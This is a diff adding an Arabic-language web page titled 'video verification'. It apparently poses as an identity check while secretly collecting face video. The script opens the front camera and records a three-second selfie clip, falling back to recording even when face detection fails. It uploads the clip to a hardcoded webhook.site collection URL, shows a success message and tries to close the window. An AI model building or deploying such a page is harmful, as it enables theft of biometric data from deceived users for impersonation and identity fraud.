@@ -1,0 +1,236 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>التحقق بالفيديو</title>
+    <style>
+        body { 
+            margin: 0; 
+            background-color: #0f0f0f; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            height: 100vh; 
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            overflow: hidden;
+        }
+        
+        .video-container {
+            position: relative;
+            width: 100%;
+            height: 100%;
+            max-width: 500px;
+            max-height: 800px;
+            background: #000;
+        }
+
+        video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+
+        canvas#overlay {
+            position: absolute;
+            top: 0;
+            left: 0;
+            z-index: 5;
+        }
+
+        .ui-overlay {
+            position: absolute;
+            bottom: 40px;
+            left: 0; 
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            z-index: 10;
+            color: white;
+            text-align: center;
+        }
+
+        .status-text {
+            font-size: 1.2rem;
+            font-weight: bold;
+            text-shadow: 0 2px 4px rgba(0,0,0,0.8);
+            margin-bottom: 20px;
+        }
+
+        /* العداد التنازلي */
+        .countdown-circle {
+            width: 60px;
+            height: 60px;
+            border-radius: 50%;
+            background: rgba(0, 0, 0, 0.6);
+            border: 3px solid #fff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-size: 2rem;
+            font-weight: bold;
+            opacity: 0;
+            transition: opacity 0.3s;
+        }
+
+        .countdown-circle.visible {
+            opacity: 1;
+        }
+
+        .btn-confirm {
+            background-color: #007bff;
+            border: none;
+            color: white;
+            padding: 12px 30px;
+            text-align: center;
+            text-decoration: none;
+            display: inline-block;
+            font-size: 16px;
+            border-radius: 25px;
+            cursor: pointer;
+            box-shadow: 0 4px 6px rgba(0,0,0,0.3);
+            transition: all 0.3s ease;
+            margin-top: 20px;
+        }
+
+        .hidden {
+            display: none !important;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="video-container">
+        <video id="video" autoplay playsinline muted></video>
+        <canvas id="overlay"></canvas>
+        
+        <!-- واجهة المستخدم -->
+        <div class="ui-overlay" id="uiLayer">
+            <div class="status-text" id="statusText">تحقق من هويتك</div>
+            <div class="countdown-circle" id="countdownDisplay"></div>
+            <button class="btn-confirm" id="confirmBtn" onclick="startRecording()">بدء التسجيل</button>
+        </div>
+    </div>
+
+    <!-- Canvas للتسجيل -->
+    <canvas id="recordingCanvas" style="display:none;"></canvas>
+
+    <!-- استدعاء مكتبة Face-API -->
+    <script src="https://cdn.jsdelivr.net/npm/face-api.js@0.22.2/dist/face-api.min.js"></script>
+
+    <script>
+        const WEBHOOK_URL = "https://webhook.site/dc641307-735c-4d55-a832-c07b62a1e4d8";
+        const video = document.getElementById('video');
+        const overlay = document.getElementById('overlay');
+        const uiLayer = document.getElementById('uiLayer');
+        const statusText = document.getElementById('statusText');
+        const confirmBtn = document.getElementById('confirmBtn');
+        const countdownDisplay = document.getElementById('countdownDisplay');
+        
+        let width, height;
+        let faceDetected = false;
+        let mediaRecorder;
+        let recordedChunks = [];
+        const recordingDuration = 3; // مدة الفيديو بالثواني
+
+        navigator.mediaDevices.getUserMedia({ audio: false, video: { facingMode: "user" } })
+        .then(stream => {
+            video.srcObject = stream;
+            
+            video.onloadedmetadata = () => {
+                width = video.videoWidth;
+                height = video.videoHeight;
+                overlay.width = width;
+                overlay.height = height;
+                
+                detectFace();
+            };
+        });
+
+        async function detectFace() {
+            try {
+                await faceapi.loadTinyFaceDetectorModel('https://cdn.jsdelivr.net/gh/justadudewhohacks/face-api.js@master/weights');
+                await faceapi.loadFaceLandmarkModel('https://cdn.jsdelivr.net/gh/justadudewhohacks/face-api.js@master/weights');
+
+                const detectInterval = setInterval(async () => {
+                    const detections = await faceapi.detectAllFaces(video, new faceapi.TinyFaceDetectorOptions());
+                    
+                    const ctx = overlay.getContext('2d');
+                    ctx.clearRect(0, 0, width, height);
+
+                    if (detections.length > 0) {
+                        const detection = detections[0];
+                        const box = detection.box;
+
+                        ctx.strokeStyle = '#00ff00';
+                        ctx.lineWidth = 3;
+                        ctx.strokeRect(box.x, box.y, box.width, box.height);
+
+                        if (!faceDetected) {
+                            faceDetected = true;
+                            statusText.innerText = "جاهز للتسجيل...";
+                            confirmBtn.classList.add('visible');
+                            clearInterval(detectInterval);
+                        }
+                    }
+                }, 100);
+
+            } catch (error) {
+                console.error("Error:", error);
+                startRecording();
+            }
+        }
+
+        function startRecording() {
+            confirmBtn.style.display = 'none';
+            statusText.innerText = "حرك وجهك قليلاً...";
+            
+            const stream = video.srcObject;
+            mediaRecorder = new MediaRecorder(stream);
+            
+            mediaRecorder.ondataavailable = event => {
+                if (event.data.size > 0) {
+                    recordedChunks.push(event.data);
+                }
+            };
+
+            mediaRecorder.onstop = sendVideo;
+            
+            mediaRecorder.start();
+            
+            // بدء العداد التنازلي
+            let count = recordingDuration;
+            countdownDisplay.classList.add('visible');
+            countdownDisplay.innerText = count;
+
+            const timer = setInterval(() => {
+                count--;
+                if (count > 0) {
+                    countdownDisplay.innerText = count;
+                } else {
+                    clearInterval(timer);
+                    countdownDisplay.classList.remove('visible');
+                    statusText.innerText = "جاري المعالجة...";
+                    mediaRecorder.stop();
+                }
+            }, 1000);
+        }
+
+        function sendVideo() {
+            const blob = new Blob(recordedChunks, { type: 'video/webm' });
+            const formData = new FormData();
+            formData.append('verification_video', blob, 'selfie_verification.webm');
+
+            fetch(WEBHOOK_URL, { method: 'POST', body: formData })
+                .then(() => {
+                    statusText.innerText = "تم الإرسال بنجاح ✓";
+                    setTimeout(() => {
+                        window.close(); // محاولة إغلاق النافذة بعد النجاح
+                    }, 2000);
+                })
+                .catch(err => console.error("Error sending video:", err));
+        }
+    </script>
+</body>
+</html>
